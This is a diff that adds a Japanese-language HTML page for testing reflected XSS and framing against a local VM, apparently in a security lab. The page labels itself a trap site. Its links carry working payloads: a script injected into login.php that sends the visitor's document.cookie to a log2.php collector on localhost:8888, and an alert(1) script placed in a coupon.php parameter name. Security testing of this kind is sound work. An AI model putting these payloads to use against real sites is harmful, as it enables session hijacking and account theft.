@@ -1,0 +1,46 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>XSS Test Page</title>
+</head>
+<body style="font-family: sans-serif;">
+
+    <h1>login.php 反射型XSS 検証ページ</h1>
+
+    <p>
+        あなたのVMのIPアドレス: <b>192.168.147.128</b> (例: 192.168.147.128)
+    </p>
+    <p>
+        あなたのPCのIPアドレス (VMから見た): <b>(LOCAL_PC_IP)</b> (例: 192.168.147.1)
+    </p>
+    <p>
+        このページは http://localhost:8888/xss_test.html で開いてください。
+    </p>
+
+<h1>罠サイト</h1>
+<p>↓にサイトが読み込まれれば脆弱です</p>
+<iframe src="http://192.168.147.128/login.php" width="800" height="600"></iframe>
+<iframe src="http://192.168.147.128/account.php?id=2" width="800" height="600"></iframe>
+
+    <h2>2. リンククリックによるXSS発火</h2>
+    <p>
+        VMにログインしているかどうかに関わらず、以下のリンクをクリックすると、VMのドメイン上でアラートが実行されます。
+    </p>
+
+    <a href="http://192.168.147.128/login.php?text=<script>document.location.href='http://localhost:8888/log2.php?c='.concat(document.cookie);</script>" 
+       target="_blank">
+       悪意のあるスクリプトを仕込んだログインページへの遷移
+    </a>
+    <br>
+    <a href="http://192.168.147.128/product.php?mode=show&id=14" 
+       target="_blank">
+       悪意のある商品ページへのリンク
+    </a>
+    <br>
+    <a href="http://192.168.147.128/coupon.php?coupon=test&<script>alert(1)</script>=foo">
+        クーポンコードだよ
+    </a>
+
+</body>
+</html>
